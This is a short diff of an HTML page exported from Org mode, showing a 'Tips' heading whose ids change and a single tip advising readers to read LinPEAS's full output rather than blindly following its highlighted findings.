-<h2 id="orgb82dc67">Tips</h2>
-<div class="outline-text-2" id="text-orgb82dc67">
+<div id="outline-container-orge249cf8" class="outline-2">
+<h2 id="orge249cf8">Tips</h2>
+<div class="outline-text-2" id="text-orge249cf8">
 <ul class="org-ul">
 <li>Run LinPEAS first but do not just follow the red findings blindly —
 read the full output before acting</li>
